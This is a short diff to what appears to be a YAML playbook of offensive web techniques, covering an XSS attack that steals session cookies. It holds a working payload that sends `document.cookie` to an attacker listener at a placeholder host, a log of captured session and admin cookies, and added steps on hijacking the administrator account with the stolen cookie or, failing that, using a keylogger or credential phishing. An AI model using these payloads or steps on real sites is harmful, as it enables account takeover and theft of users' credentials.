@@ -27,5 +27,7 @@ techniques:
       - '[Listener 8000] GET /?c=PHPSESSID=9a8fbc...; admin_session=eyJhb...'
     commonMistakes:
       - 'If `<script>` tags are stripped, use image event handler: `<img src=x onerror="fetch(''http://{{LHOST}}:8000/?c=''+document.cookie)">`.'
+    ifSuccess: Session cookie captured! Import cookie into browser to hijack administrator account.
+    ifFailure: Cookie has `HttpOnly` flag. Try keylogger payload or form credential phishing.
     references:
       - https://portswigger.net/web-security/cross-site-scripting
